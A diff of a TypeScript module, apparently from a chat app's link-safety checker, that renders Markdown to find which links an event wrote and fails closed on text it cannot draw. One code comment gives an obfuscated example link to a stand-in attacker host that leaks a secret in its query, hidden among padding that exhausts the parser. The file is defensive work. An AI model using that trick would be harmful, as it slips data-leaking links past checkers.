@@ -30,10 +30,12 @@
 // characters are `*`, `_` and `~`, so it is never parsed and is compared as written and without those marks (`MARKS`).
 //
 // A string that can't be drawn (past `PARSE_BUDGET`, the answer check's own bound, or the nesting bound; the parser
-// out of stack; more than `GROUPS_MAX` choices in one run; a drawn text too long to store) makes its event undrawable: every typed link then counts as
-// written by it (fail closed). Comparing only its raw text would grant `ht[tp](x)s:/[/](x)evil.example.com/?d=SEC[RE](x)T`
-// beside 14,000 characters of `[](x)`, which the chat draws as a clean address and nothing else. An answer the S-26
-// check kept fits the same budget, so this is a hostile or broken text, not a long one.
+// out of stack; more than `GROUPS_MAX` choices in one run; a drawn text too long to store) makes its event undrawable:
+// every typed link then counts as written by it (fail closed). Comparing only its raw text would grant
+// `ht[tp](x)s:/[/](x)evil.example.com/?d=SEC[RE](x)T` beside 40,000 characters of `[](x)`, which the chat draws as a
+// clean address and nothing else. What it costs: an answer with a web address in it that is past the budget was already
+// replaced by the S-26 check, so the one ordinary text this refuses is an answer with no address at all past about
+// 75,000 characters. After it the chat grants no new typed link (FEATURE_MAP.md, S-29 gaps).
 //
 // On a send the BrandAgent reads each event's stored text and compares (`linksWrittenIn`): no parse, no budget.
 import { decodeNamedCharacterReference } from 'decode-named-character-reference'
@@ -47,7 +49,7 @@ import { containerDepth, TYPED_MAX_DEPTH } from './typed-links-text.ts'
 
 /** The most choices (raw HTML, each image host, an image with no alt) one run of characters may hold: 64 ways to draw it. */
 export const GROUPS_MAX = 6
-/** The most characters the other ways to draw a string's runs may take (`variants`), and an event's whole drawn text. */
+/** The most characters the other ways to draw a string's runs may take (`variants`). */
 const VARIANTS_MAX = 131_072
 /** Past this an event is undrawable: its row must stay well inside a Durable Object's 2 MB row limit. */
 export const DRAWN_MAX = 600_000
@@ -55,6 +57,7 @@ export const DRAWN_MAX = 600_000
 const NEEDS_DRAWING = /[[<&\\`]/
 /** Emphasis and strikethrough marks: the only characters Markdown takes out of a run of a string with no `NEEDS_DRAWING`. */
 const MARKS = /[*_~]/g
+const unmarked = (s: string) => s.replace(MARKS, '')
 /** Characters with no width (a zero-width space, a soft hyphen, a direction mark): never part of what a person reads. */
 const UNSEEN = /\p{Cf}/gu
 /** A text as compared: lower case, without characters a person can't see. */
@@ -218,9 +221,10 @@ function toDraw(text: string): string | null {
   return NEEDS_DRAWING.test(kept) ? kept : null
 }
 
-function draw(text: string, budget: ParseBudget): { drawn: string | null; why?: string } {
+/** A string's drawn text; `plain` when it needs no drawing (then `''`); null with `why` when it can't be drawn. */
+function draw(text: string, budget: ParseBudget): { drawn: string | null; plain?: true; why?: string } {
   const kept = toDraw(text)
-  if (kept === null) return { drawn: '' }
+  if (kept === null) return { drawn: '', plain: true }
   const cost = parseCost(kept)
   if (cost > budget.left) return { drawn: null, why: 'budget' }
   if (containerDepth(kept) > TYPED_MAX_DEPTH) return { drawn: null, why: 'depth' }
@@ -278,14 +282,16 @@ export function drawEvent(strings: readonly string[], budget: ParseBudget = pars
   const failed = new Set<string>()
   for (const text of strings) {
     const views = [text]
-    if (toDraw(text) !== null) {
-      const d = draw(text, budget)
-      if (d.drawn === null) { failed.add(d.why ?? ''); continue }
+    const d = draw(text, budget)
+    if (d.drawn === null) { failed.add(d.why ?? ''); continue }
+    if (d.plain) {
+      if (unmarked(text) !== text) views.push(unmarked(text))
+    } else {
       views.push(d.drawn)
       // References the renderer left as written (inside a literal link, or code).
       if (d.drawn.includes('&') && dereferenced(d.drawn) !== d.drawn) views.push(dereferenced(d.drawn))
       lines.push(...views.slice(1))
-    } else if (MARKS.test(text)) views.push(text.replace(MARKS, ''))
+    }
     for (const view of views) {
       for (const m of view.matchAll(WRITTEN)) {
         const run = /^www\./i.test(m[0]) ? `https://${m[0]}` : m[0]
@@ -318,7 +324,7 @@ const HOST_CHAR = /[a-z0-9.-]/
  */
 function held(u: URL, origin: boolean, seen: string): boolean {
   const forms = origin ? [u.host] : [u.host + u.pathname + u.search, ...(u.pathname === '/' ? [u.host + u.search] : [])]
-  const needles = new Set(forms.flatMap(f => [f, decoded(f)]).flatMap(f => [f, f.replace(MARKS, '')]).map(norm))
+  const needles = new Set(forms.flatMap(f => [f, decoded(f)]).flatMap(f => [f, unmarked(f)]).map(norm))
   for (const needle of needles) {
     for (let at = seen.indexOf(needle); at >= 0; at = seen.indexOf(needle, at + 1)) {
       if (at > 0 && HOST_CHAR.test(seen[at - 1]!)) continue
@@ -334,7 +340,7 @@ function held(u: URL, origin: boolean, seen: string): boolean {
 /** Everything compared for one event: its strings as written (joined by line breaks), without `MARKS`, and as drawn. */
 export function seenText(text: string, drawn: string): string {
   const raw = norm(text)
-  const bare = raw.replace(MARKS, '')
+  const bare = unmarked(raw)
   return `${raw}\n${bare === raw ? '' : `${bare}\n`}${drawn}`
 }
 
